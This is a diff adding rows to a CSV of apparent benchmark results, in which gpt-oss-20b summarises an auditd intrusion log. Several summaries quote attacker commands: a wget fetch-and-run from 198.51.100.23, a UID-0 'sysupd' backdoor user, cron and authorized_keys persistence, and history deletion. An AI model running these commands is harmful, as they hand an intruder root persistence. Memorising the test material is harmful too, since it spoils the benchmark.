@@ -6509,3 +6509,134 @@ Overall, the log documents an external attacker gaining SSH access as a non‑ro
 - **Session end**: The backup session was closed and logged out.  
 
 Overall, the log shows an attacker successfully exploiting a non‑root account, escalating to root, installing a persistent privileged account, and securing future access.",4,4,http://127.0.0.1:8080/,17.05,stop,664,summary,False,0.7,client,{},,,
+2026-12-04T13:19:14,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,1,5707,1745.7,3269.08,268,7234.7,36.91,8.98,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a clear sequence of a successful compromise that begins with a series of failed SSH root‑login attempts from the IP 203.0.113.45. Shortly thereafter, the same IP successfully authenticates as the “backup” user via SSH, triggering a PAM session and establishing a new login session (session 2). Once logged in, the attacker uses `sudo` to gain root privileges and executes a series of malicious commands: it downloads an external shell script (`upd.sh`) with `wget`, makes it executable, and runs it. The script creates a new root‑equivalent user “sysupd”, drops a cron job (`/etc/cron.d/sysupd`), and writes an SSH authorized key into `/root/.ssh/authorized_keys`, enabling future persistence. Finally, the attacker cleans up by removing the `.bash_history` file before logging out. This log records a complete post‑exploit activity that establishes a foothold and persistence on the system.",4,1,http://127.0.0.1:8080/,12.1,stop,265,summary,False,0.7,client,{},,,
+2026-12-04T13:19:14,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,1,5707,3280.9,1739.47,448,8798.6,50.8,12.08,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","The audit log shows a clear compromise chain:
+
+1. **Failed root logins** – Several SSH authentication attempts from 203.0.113.45 failed for the root account, indicating a brute‑force or credential‑guessing attack.
+
+2. **Successful backup login** – An SSH session as the user *backup* succeeded. The user logged in, opened a session, and performed a series of commands.
+
+3. **Privilege escalation** – Using `sudo`, the attacker downloaded a shell script (`upd.sh`) from `http://198.51.100.23`, made it executable, and executed it.  
+   - The script created a new system user *sysupd* with UID/GID 0, root home `/root`, and the default shell.
+   - It added a cron job (`/etc/cron.d/sysupd`) and an SSH key to `/root/.ssh/authorized_keys`, establishing persistence.
+   - The attacker also removed the *backup* user’s command history (`rm /home/backup/.bash_history`).
+
+4. **Session termination** – The compromised session was logged out cleanly.
+
+In short, after a failed brute‑force on root, an attacker logged in as *backup*, used `sudo` to download and run a malicious script that created a privileged back‑door user, installed a cron job, and added an SSH key for future access. This activity is captured in the audit trail from login to cleanup.",4,2,http://127.0.0.1:8080/,12.1,stop,603,summary,False,0.7,client,{},,,
+2026-12-04T13:19:14,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,1,5707,2604.6,2191.09,271,6506.5,41.5,9.11,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a series of failed SSH root login attempts from 203.0.113.45, followed by a successful login as the user **backup** from the same IP. The backup user runs `sudo` to download a shell script (`upd.sh`) via `wget`, makes it executable, and executes it. This script creates a new root‑privileged account **sysupd** (UID 0, home /root, shell /bin/bash), installs a cron job (`/etc/cron.d/sysupd`) and writes an SSH authorized key to `/root/.ssh/authorized_keys`, effectively giving the attacker persistent root access. The session ends cleanly, with the backup user logging out after the script finishes. This log records a clear privilege escalation and persistence installation on the system.",4,3,http://127.0.0.1:8080/,12.1,stop,429,summary,False,0.7,client,{},,,
+2026-12-04T13:19:14,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,1,5707,3338.8,1709.3,408,8238.6,49.4,11.58,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","**AuditD Log Summary (1794409437 – 1794409530)**  
+
+1. **Failed root logins** – Five attempts from 203.0.113.45 to SSH as `root` failed.  
+2. **Successful login** – The account `backup` logged in from the same IP, opens an SSH session, and gains a new session ID (ses=2).  
+3. **Privilege escalation** – `backup` runs `sudo` commands:  
+   - Downloads a script (`upd.sh`) via `wget` from `http://198.51.100.23` into `/tmp/.upd.sh`.  
+   - Makes the script executable (`chmod +x`).  
+   - Executes the script with `bash`.  
+4. **Script actions** – The script (executed as root) performs the following:  
+   - Creates a new user `sysupd` with UID/GID 0, home `/root`, and shell `/bin/bash`.  
+   - Adds a cron job by writing `/etc/cron.d/sysupd`.  
+   - Adds a line to `/root/.ssh/authorized_keys`, giving the attacker SSH access as root.  
+5. **Cleanup** – The attacker deletes `~backup/.bash_history` and terminates the session.  
+
+**Conclusion** – An attacker performed a successful SSH login as a non‑root user, used `sudo` to download and run a malicious script, created a privileged backdoor user, set up a cron job, and added an SSH key for root. The activity is clearly malicious and indicates a compromise.",4,4,http://127.0.0.1:8080/,12.1,stop,334,summary,False,0.7,client,{},,,
+2026-12-04T13:19:29,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,2,5707,1763.3,3236.57,298,7814.8,38.0,9.58,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a burst of failed SSH login attempts as the *root* user from the remote host 203.0.113.45. Shortly after, the same host successfully authenticates as the *backup* user. From that session the attacker:
+
+1. Executes `wget` to download a script (`/tmp/.upd.sh`) from an external server, makes it executable, and runs it with root privileges.
+2. The script creates a new user *sysupd* with UID 0, installs a cron job (`/etc/cron.d/sysupd`) and adds an SSH key to `/root/.ssh/authorized_keys`.
+3. It cleans up by deleting the backup user’s bash history.
+
+In short, the log documents a successful compromise of the *backup* account, elevation to root, installation of a back‑door user and persistence mechanism, and removal of forensic traces.",4,1,http://127.0.0.1:8080/,14.43,stop,499,summary,False,0.7,client,{},,,
+2026-12-04T13:19:29,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,2,5707,3316.9,1720.56,246,5316.9,46.08,8.63,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a clear sequence of compromise activity. Several failed SSH login attempts as root from the same IP (203.0.113.45) are followed by a successful authentication as the “backup” account. The backup user then elevates privileges with sudo, downloads a script (`upd.sh`) via wget, makes it executable and runs it. The script creates a new UID‑0 user named **sysupd**, installs a cron job, appends a public key to `/root/.ssh/authorized_keys`, and cleans the attacker’s shell history. The session ends cleanly, leaving a persistent back‑door user. In short: remote attacker gained shell access, escalated to root, added a privileged back‑door, and left a scheduled persistence mechanism.",4,2,http://127.0.0.1:8080/,14.43,stop,357,summary,False,0.7,client,{},,,
+2026-12-04T13:19:29,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,2,5707,2635.3,2165.63,642,11774.4,54.44,14.41,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","**Auditd Log Summary (1794409437‑1794409530)**  
+
+- **Early 8 AM** – A series of failed SSH logins as **root** from the IP 203.0.113.45.  
+- **8:04 AM** – The account **backup** successfully authenticates via SSH from the same IP.  
+- **8:04 – 8:07 AM** – `backup` runs a short command sequence as root (via `sudo`):  
+  * `id`, `uname`, `cat /etc/passwd` → basic reconnaissance.  
+  * `wget http://198.51.100.23/upd.sh -O /tmp/.upd.sh` → download of a script.  
+  * `chmod +x /tmp/.upd.sh` → make it executable.  
+  * `bash /tmp/.upd.sh` → execute the downloaded script.  
+- **Script actions** (logged by audit):  
+  * Creates a new user **sysupd** with UID 0, GID 0, home `/root`, shell `/bin/bash`.  
+  * Adds a cron job (`/etc/cron.d/sysupd`) that runs the script at reboot.  
+  * Adds the attacker’s public key to `/root/.ssh/authorized_keys` for future SSH access.  
+  * Deletes `/home/backup/.bash_history` to cover tracks.  
+- **8:05 AM** – Session ends cleanly (`session_close` and `logout`).  
+- **8:58 AM** – Systemd‑tmpfiles cleanup starts and stops normally (no further malicious activity recorded).
+
+**Key take‑aways**
+
+1. The system was **compromised** via an SSH brute‑force attempt that eventually succeeded under the `backup` account.  
+2. The attacker used `sudo` to run a malicious script, **escalated privileges** to root, created a persistent privileged user (`sysupd`), and installed a **cron‑based persistence** mechanism plus an SSH key for future access.  
+3. The attacker performed basic reconnaissance (reading `/etc/passwd`) and scrubbed evidence (deleted `.bash_history`).  
+
+This log indicates a full compromise and persistence installation; immediate remediation (revoking the `sysupd` user, removing the malicious cron job and SSH key, and investigating further) is required.",4,3,http://127.0.0.1:8080/,14.43,stop,663,summary,False,0.7,client,{},,,
+2026-12-04T13:19:29,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,2,5707,3375.1,1690.91,347,7199.6,48.06,10.57,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","The audit log shows a clear compromise proceeding in stages:
+
+1. **Failed root logins** from IP 203.0.113.45 (multiple attempts).
+2. **Successful login as the “backup” account** from the same IP, creating a new session (uid 1003).
+3. The backup user ran **sudo commands**:  
+   * `wget` downloaded a script to `/tmp/.upd.sh` from `http://198.51.100.23/upd.sh`.  
+   * The script was made executable and executed as root.  
+   * Inside the script a new root‑privileged user **“sysupd”** was created (`useradd -o -u 0 -g 0 …`).  
+   * A cron job (`/etc/cron.d/sysupd`) and an SSH authorized_keys entry were added for persistence.
+4. Cleanup actions (`rm -f .bash_history`) were performed, and the session was closed.
+
+In short, an attacker exploited the “backup” account, escalated to root via sudo, downloaded and ran a malicious script that added a back‑door user, scheduled a cron job, and installed an SSH key for future access.",4,4,http://127.0.0.1:8080/,14.43,stop,456,summary,False,0.7,client,{},,,
+2026-12-04T13:19:43,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,3,5707,1754.0,3253.76,578,12544.5,46.0,14.3,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","**Auditd Log Summary**
+
+- **Initial brute‑force attempts**  
+  – Several failed SSH authentication attempts for the account **root** from the host **203.0.113.45**.  
+  – The failures use PAM and are recorded with `res=failed`.
+
+- **Successful compromise**  
+  – A later SSH login succeeds using the account **backup** (same IP).  
+  – The session obtains a new audit session ID (2) and the user’s `auid` changes from 4294967295 to **1003**.
+
+- **Privilege escalation**  
+  – Once logged in, the backup user runs `sudo` commands (all recorded with `uid=0` after the `PAM:accounting` step).  
+  – The user downloads a script (`wget http://198.51.100.23/upd.sh`) to `/tmp/.upd.sh`, makes it executable, and executes it.
+
+- **Malicious actions performed by the script**  
+  1. **Creates a new root‑privileged user**  
+     - `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash sysupd`  
+     - The `ADD_USER` event confirms the new user `sysupd` was added with UID 0.
+  2. **Adds persistence**  
+     - Creates a cron file `/etc/cron.d/sysupd` and a script in `/root/.ssh/authorized_keys`, giving the new user SSH key‑based access.
+  3. **Clears evidence**  
+     - Deletes `/home/backup/.bash_history` to remove command history.
+
+- **Session closure**  
+  - The backup user logs out cleanly (`USER_END` & `USER_LOGOUT` events).
+
+- **Other system activity**  
+  - A `systemd-tmpfiles-clean` service runs later, unrelated to the intrusion.
+
+**Conclusion**  
+The audit log documents a successful intrusion: an attacker gained access via a compromised “backup” account, used `sudo` to elevate to root, installed a new privileged user, added persistence via cron and SSH keys, and removed traces. Immediate containment and forensic investigation are required.",4,1,http://127.0.0.1:8080/,14.31,stop,506,summary,False,0.7,client,{},,,
+2026-12-04T13:19:43,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,3,5707,2627.6,2171.93,429,9718.5,44.04,12.35,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a quick compromise of a Linux host:
+
+1. **Brute‑force attempts** – Several failed root logins from IP 203.0.113.45 via SSH.  
+2. **Successful non‑root login** – The “backup” user eventually authenticates (PAM succeeds) and opens a session.  
+3. **Privilege escalation** – The backup session uses `sudo` to download a shell script (`upd.sh`) from an external server, makes it executable, and runs it.  
+4. **Malicious activity** – The script creates a new user **sysupd** with UID 0, writes a cron job `/etc/cron.d/sysupd`, and appends a public key to `/root/.ssh/authorized_keys`, establishing persistence and root access.  
+5. **Cleanup** – The script removes the backup user’s bash history before the session ends.  
+6. **System housekeeping** – A systemd‑tmpfiles‑clean service starts and stops normally.
+
+In short, after a failed brute‑force attack, an attacker logged in as `backup`, ran a malicious script that created a privileged user, added persistence via cron and SSH keys, and cleaned up traces before logging out.",4,2,http://127.0.0.1:8080/,14.31,stop,753,summary,False,0.7,client,{},,,
+2026-12-04T13:19:43,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,3,5707,3306.0,1726.25,406,8688.0,46.62,11.99,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": true, ""sysupd"": true}","**Audit log summary**
+
+The log shows a successful compromise of the host from IP 203.0.113.45.  
+After a brief burst of failed SSH authentication attempts for the root account, an attacker gains a shell as the *backup* user (UID 1003).  
+
+Using `sudo`, the attacker:
+
+1. Downloads a shell script (`/tmp/.upd.sh`) from `http://198.51.100.23/upd.sh`.  
+2. Makes the script executable and runs it.  
+3. The script creates a privileged account **sysupd** with UID 0, GID 0, home `/root` and shell `/bin/bash`.  
+4. It writes a cron job (`/etc/cron.d/sysupd`) and a new `authorized_keys` file in `/root/.ssh/`, giving the attacker root‑level SSH access.  
+5. The attacker cleans up by deleting its own shell history.
+
+The session ends cleanly with a PAM session close and logout. The activities indicate a successful privilege escalation and persistence installation.",4,3,http://127.0.0.1:8080/,14.31,stop,721,summary,False,0.7,client,{},,,
+2026-12-04T13:19:43,cmp-eng-vllm-worker-gpt-oss-20b,openai/gpt-oss-20b,out_audit/audit.log,3,5707,3367.2,1694.87,293,6372.7,45.82,9.74,"{""attacker_ip"": true, ""account"": true, ""c2_ip"": false, ""sysupd"": true}","The audit log shows a failed root SSH login attempt from 203.0.113.45, followed by a successful SSH login as the “backup” account from the same host. The “backup” user then uses `sudo` to download a shell script (`upd.sh`) from an external server, makes it executable, and runs it. The script creates a new user named **sysupd** with UID 0, installs a cron job and an SSH authorized‑key file in the root account, and otherwise performs privileged operations. Finally the session is closed, the user logs out, and the system runs a normal `systemd-tmpfiles-clean` service. In short, an attacker remotely gained a “backup” login, escalated to root, installed a persistent backdoor, and then cleaned up the audit trail.",4,4,http://127.0.0.1:8080/,14.31,stop,528,summary,False,0.7,client,{},,,
